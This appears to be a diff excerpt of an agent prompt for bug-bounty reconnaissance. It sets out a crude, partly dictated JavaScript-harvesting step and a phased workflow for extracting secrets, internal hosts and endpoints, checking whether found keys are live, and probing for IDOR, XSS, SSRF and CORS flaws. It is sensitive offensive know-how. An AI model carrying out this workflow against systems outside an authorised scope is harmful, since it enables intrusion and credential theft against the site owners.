+  [ ] dev/stg host with weaker auth? → test there, confirm on prod safely
+  [ ] Wildcard DNS? → puredns wildcard filtering MANDATORY before httpx
+  [ ] CT shows NEW subdomain (days old)? → fresh code = fresh bugs
+  [ ] GitHub org has Actions artifacts? → download + trufflehog
+```
+
+---
+
+REFERENCES (COMPLETE)
+
+- Subfinder: https://github.com/projectdiscovery/subfinder
+- Amass: https://github.com/owasp-amass/amass
+- HTTPx: https://github.com/projectdiscovery/httpx
+- Nuclei: https://github.com/projectdiscovery/nuclei
+- FFuf: https://github.com/ffuf/ffuf
+- Feroxbuster: https://github.com/epi052/feroxbuster
+- Naabu: https://github.com/projectdiscovery/naabu
+- Waybackurls: https://github.com/tomnomnom/waybackurls
+- GAU: https://github.com/lc/gau
+- Arjun: https://github.com/s0md3v/Arjun
+- Trufflehog: https://github.com/trufflesecurity/trufflehog
+- Gitleaks: https://github.com/gitleaks/gitleaks
+- Cloud_enum: https://github.com/initstring/cloud_enum
+- PureDNS: https://github.com/d3mondev/puredns
+- DNSx: https://github.com/projectdiscovery/dnsx
+- CDNCheck: https://github.com/projectdiscovery/cdncheck
+- TLSx: https://github.com/projectdiscovery/tlsx
+- Wafw00f: https://github.com/EnableSecurity/wafw00f
+- WhatWeb: https://github.com/urbanadventurer/WhatWeb
+- WPScan: https://github.com/wpscanteam/wpscan
+- Subzy: https://github.com/LukaSikic/subzy
+- theHarvester: https://github.com/laramies/theHarvester
+- Shodan CLI: https://cli.shodan.io/
+- AlterX: https://github.com/projectdiscovery/alterx
+- Gotator: https://github.com/Josue87/gotator
+- ASNMap: https://github.com/projectdiscovery/asnmap
+- Metabigor: https://github.com/j3ssie/metabigor
+- SourceMapper: https://github.com/denandz/sourcemapper
+- Can I Take Over XYZ: https://github.com/EdOverflow/can-i-take-over-xyz
+
+----------------------------------
+
+
+JS ANALYSIS:-
+----------------------------------
+
+First of all, you have to retrieve. or get. All we JS files. Which means JavaScript. Files. Inline. JavaScript, Outline JavaScript, Runtime JavaScript, JavaScript. Bundles. Anything you can able to find about JavaScript. Any JavaScript file you can able to find. About the whole reconnaissance data from till now you. Did. You have to. Retrieve it. Make sure there are many many duplicates. Here. Because a single JavaScript file and a single JavaScript code may fucking all over the infrastructure. And all over the subdomains. So make sure. Reduce. Duplicates. And we use all the till now reconnaissance data. with which you gathered. till now. With all the above steps. Plus, also use other tools. Which you think is the most helpful? And very, very worthy to try on. Try it. No hesitation.  You have to suck. All the JavaScript. s from the whole scope infrastructure, not only the one, two or three domains subdomain. But from the whole infrastructure. Likewise. You are hungry. For five days. And if someone gives you a plate of dinner. You make sure to suck. And lick. Each and every. particle of the. dinner. Likewise, you have to suck. Each and every possible JavaScript file from the whole infrastructure which are in scope. No mistakes. No. Or gotten JavaScript. And you have to make a whole long list. Of the JavaScript exact URLs which you have. found and keep saving it. In a single file, make sure no duplicates. And no Other noises.
+ Now this is the thing which you must have to do. But now after this. After having the whole sucked and fucked  Every single JavaScript file. from the infrastructure. There are a bunch of techniques, which you have to utilze.
+
+**JS Collection + Exhaustive Analysis Workflow (continuation of your agentic prompt)**
+
+After you have completed the full-scope JavaScript collection phase exactly as instructed above (every reachable JS file, inline, external, bundled, runtime, chunk, worker, service-worker, source-map, .map, webpack/vite/parcel/rollup output, CDN, third-party, subdomain, path, parameter, etc., deduplicated into a single clean list of exact URLs saved to one file with zero noise and zero duplicates), proceed immediately to the analysis phase below. Do not skip any step. Process the entire list. Important/high-value items first.
+
+### Phase 0 – Preparation & Prioritization (do this first)
+1. Save the final deduplicated list as `all_js_urls.txt` (one URL per line, absolute URLs only).
+2. Create working directories: `js_raw/`, `js_beautified/`, `js_sourcemaps/`, `js_extracted/`, `js_secrets/`, `js_endpoints/`, `js_findings/`.
+3. Prioritize the list:
+   - First: main app bundles, authenticated/area JS, admin/dashboard/portal JS, API client JS, config/bootstrap JS, webpack/vite runtime chunks that look large or recent.
+   - Second: any JS that contains “config”, “env”, “secret”, “key”, “token”, “auth”, “api”, “endpoint”, “internal”, “admin”, “debug”, “dev”, “staging”, “prod”, “map”.
+   - Third: everything else (still process all of them).
+4. For every URL, record: final status code, content-type, content-length, last-modified/ETag if present, whether it is a source map, whether it is minified, and the referring page(s).
+
+### Phase 1 – Download & Normalize Every File
+- Download every URL in the list (handle redirects, keep original and final URL).
+- Save raw bytes as `js_raw/<hash_or_sanitized_name>.js`.
+- Detect and download accompanying `.map` / source-map files (look for `//# sourceMappingURL=` and `//@ sourceMappingURL=` comments, also try common patterns: same path + `.map`, `.js.map`, etc.).
+- Beautify / prettify every file (js-beautify, prettier, or equivalent) into `js_beautified/`. Keep original minified version too.
+- If a source map exists, reconstruct original sources into `js_sourcemaps/` and treat those reconstructed files as first-class targets for analysis.
+
+### Phase 2 – Static Extraction (run on every file – raw + beautified + reconstructed sources)
+Run the following extractions on **every** JavaScript file. Save results into structured files under `js_extracted/` and aggregate into global files.
+
+**Mandatory extractions (do all of them):**
+
+1. **Endpoints / URLs / Paths / Routes**
+   - Absolute URLs (http/https/ws/wss)
+   - Relative paths, API routes, GraphQL endpoints, WebSocket endpoints
+   - Template strings / string concatenations that build URLs
+   - Fetch, axios, XMLHttpRequest, jQuery.ajax, $.get/post, navigator.sendBeacon, EventSource, WebSocket constructors
+   - Router definitions (React Router, Vue Router, Angular routes, Next.js pages, etc.)
+   - Hard-coded paths that look like internal APIs (`/api/v1/`, `/internal/`, `/admin/`, `/graphql`, `/_next/`, etc.)
+   - Output: `endpoints_all.txt`, `endpoints_interesting.txt` (prioritize those containing auth, admin, internal, debug, upload, delete, config, secret, token, key, user, password, reset, etc.)
+
+2. **Secrets, Credentials, Keys, Tokens**
+   - API keys, AWS keys (AKIA…), Google API keys, Stripe, Twilio, SendGrid, Slack, GitHub, GitLab, JWT secrets, private keys (RSA/EC/SSH), basic-auth, bearer tokens, OAuth client secrets, Firebase, Supabase, MongoDB connection strings, database credentials, SMTP credentials, encryption keys, HMAC secrets, session secrets, hard-coded passwords, “password =”, “secret =”, “token =”, “key =”, “apikey”, “api_key”, “access_token”, “refresh_token”, “client_secret”, “private_key”, “BEGIN PRIVATE KEY”, “BEGIN RSA PRIVATE KEY”, etc.
+   - High-entropy strings (Shannon entropy + base64/hex patterns of typical key lengths)
+   - Environment variables and process.env / import.meta.env references that leak values
+   - Output: `secrets_candidates.txt` + severity-tagged findings. Immediately flag anything that looks live.
+
+3. **Internal IPs, Hostnames, Domains, Cloud Metadata**
+   - Private IP ranges (10., 172.16-31., 192.168., 127., 169.254., ::1, fc00:, etc.)
+   - Internal hostnames, .local, .internal, .corp, staging/dev/qa domains
+   - Cloud metadata endpoints (169.254.169.254, metadata.google.internal, etc.)
+   - S3 / GCS / Azure blob URLs, cloudfront, etc.
+   - Output: `internal_assets.txt`
+
+4. **Sensitive Functionality & Dangerous Patterns**
+   - eval, Function(), setTimeout/setInterval with string, document.write, innerHTML assignments from untrusted data, dangerouslySetInnerHTML, v-html, etc.
+   - postMessage listeners without origin checks
+   - localStorage / sessionStorage / indexedDB usage of tokens or PII
+   - CORS misconfiguration indicators, wildcard origins
+   - Debug / developer flags (DEBUG = true, isDev, NODE_ENV checks that expose extra endpoints)
+   - Feature flags that unlock admin or privileged functionality
+   - File upload / download logic, path traversal indicators
+   - Authentication/authorization logic (role checks, JWT decode without verify, etc.)
+   - Crypto usage (weak algorithms, hard-coded IVs/salts, custom crypto)
+   - Output: `dangerous_patterns.txt`
+
+5. **Comments, TODOs, FIXMEs, credentials in comments, old endpoints, developer notes**
+   - Extract all comments. Look for “TODO”, “FIXME”, “HACK”, “XXX”, “password”, “secret”, “remove before prod”, internal URLs, credentials left in comments.
+   - Output: `comments_interesting.txt`
+
+6. **Third-party & Supply-chain**
+   - Identify every external library and version (from comments, package names, webpack module names, source maps).
+   - Note any known vulnerable versions later.
+
+7. **Source maps & original source recovery**
+   - If source maps exist, recover original TypeScript/JSX/Vue/Svelte files and re-run all extractions on them. Source maps frequently contain the real secrets and endpoints that were stripped from the minified bundle.
+
+### Phase 3 – Dynamic / Runtime Analysis (where possible)
+- Load the application in a controlled browser context (headless or instrumented) and force loading of every discovered JS file.
+- Hook:
+  - fetch / XMLHttpRequest / WebSocket
+  - localStorage / sessionStorage setItem
+  - postMessage
+  - eval / Function
+- Capture runtime-constructed URLs, tokens that appear only after authentication, and any network requests triggered by the JS.
+- If the target requires authentication, perform the analysis both unauthenticated and authenticated (use any valid low-privilege account you have in scope).
+- Monitor for client-side only endpoints that never appear in static analysis.
+
+### Phase 4 – Vulnerability Hunting on Extracted Data (systematic checklist – do every item)
+For every extracted endpoint, secret, internal asset, and dangerous pattern, test or note the following (respect scope and rules of engagement):
+
+**A. Secrets & Credentials**
+- Validate whether keys/tokens are live (with extreme care – never abuse, only confirm existence if allowed).
+- Check for hard-coded credentials usable for further access.
+- Look for JWT secrets that allow forging tokens.
+- Check for exposed private keys or SSH keys.
+
+**B. Endpoint Security**
+- Missing authentication / authorization on sensitive endpoints.
+- IDOR / broken object level authorization on any ID parameters found in JS.
+- Mass assignment / excessive data exposure.
+- GraphQL introspection or overly permissive queries if GraphQL endpoints found.
+- Debug / admin / internal endpoints left accessible.
+- CORS misconfigurations that allow credentialed cross-origin access.
+- WebSocket endpoints lacking origin or authentication checks.
+
+**C. Client-Side Vulnerabilities**
+- DOM XSS sinks (innerHTML, document.write, eval, etc.) with controllable sources.
+- postMessage origin validation missing → XSS or data theft.
+- Prototype pollution (if jQuery or vulnerable libraries + merge patterns).
+- Open redirects constructed in JS.
+- Clickjacking / UI redress if frame-busting is absent or weak.
+- Sensitive data in localStorage/sessionStorage that can be stolen via XSS.
+- Insecure random / weak crypto for security-sensitive operations.
+
+**D. Information Disclosure**
+- Internal IPs, hostnames, staging environments, backup endpoints, old API versions.
+- Source maps exposing original source code and comments.
+- Environment configuration leakage (API base URLs for internal services, feature flags, etc.).
+- Comments revealing business logic, credentials, or internal architecture.
+
+**E. Supply Chain / Dependency Issues**
+- Known vulnerable library versions (cross-reference with vulnerability databases).
+- Outdated packages that introduce XSS, prototype pollution, or RCE in the client.
+
+**F. Business Logic & Other**
+- Client-side only price/quantity/role checks that can be bypassed.
+- Hidden admin or privileged functionality revealed only in JS.
+- Insecure direct object references revealed by parameter names.
+- Any endpoint that accepts user-controlled URLs or file paths (SSRF, LFI, path traversal candidates).
+
+### Phase 5 – Tools & Automation Workflow (use these or equivalents – run them systematically)
+- Download & normalize: curl/wget + custom scripts, httpx, or equivalent.
+- Beautify: js-beautify / prettier.
+- Endpoint & secret extraction: custom regex + LinkFinder / SecretFinder / trufflehog / gitleaks / semgrep / noseyparker / manual review of high-entropy strings.
+- Source map recovery: source-map / webpack source-map tools / online or local reconstructors.
+- Static analysis: semgrep (with JS/TS rulesets for XSS, secrets, eval, etc.), ESLint security plugins, retire.js for known vulnerable libraries.
+- Runtime: browser DevTools protocol / Playwright / Puppeteer with request interception and storage hooks.
+- Aggregation: keep everything in structured text/JSON so findings can be correlated (endpoint → which JS files reference it → which secrets appear near it).
+- Deduplication of findings across the entire set of JS files.
+
+### Phase 6 – Reporting & Continuous Improvement
+- For every confirmed or high-confidence finding produce:
+  - Exact JS file URL(s) + line numbers (beautified + original)
+  - The vulnerable/interesting snippet
+  - Extracted endpoint/secret/internal asset
+  - Why it is interesting / potential impact
+  - Suggested next manual verification steps
+- Maintain a live `js_findings.json` or markdown report that grows as analysis progresses.
+- After finishing the full list, re-scan any newly discovered endpoints or domains that appeared inside the JS (feed them back into the broader recon pipeline).
+- If new JS files are discovered during runtime or from new endpoints, add them to the list and analyze them with the same rigor.
+
+### Absolute Rules for the Agent
+- Process **every** JavaScript file in the collected list. No sampling.
+- Important / high-signal files first, but nothing is left behind.
+- Prefer precision over speed: false negatives are worse than slower analysis.
+- Never invent findings. Only report what is actually present in the files or observed at runtime.
+- Respect the program’s scope and rules of engagement at all times.
+- When a secret or internal endpoint is found, treat it as high priority and investigate further within scope.
+- Keep all intermediate artifacts (raw, beautified, extracted lists, source maps) so the analysis is reproducible.
+- Continuously update the master list of JS URLs if new ones appear during analysis.
+
+* EDUCATED GUESS :- In this final step of recon, You have to guess, like you have to purely predict or guess the things. What I mean by guess? You don't have to run any specific tool. You may run, but this is last step of reconnaissance. Until now, you have each and every knowledge of the target. You know the target and the whole infrastructure even more than the senior developer of that website or the company. Now, after getting this much information, you also know what things next are the most valuable things to do immediately after having this all the recon data. Go through all the files you saved in this whole process of reconnaissance, active, passive, both, all tools, all output, all methods, each and everything, and guess what next low-hanging fruit you may try, and that's very worth trying. Try each and every possibility you know and you think this is very worth trying for now after reading and coming from this larger recon phase.
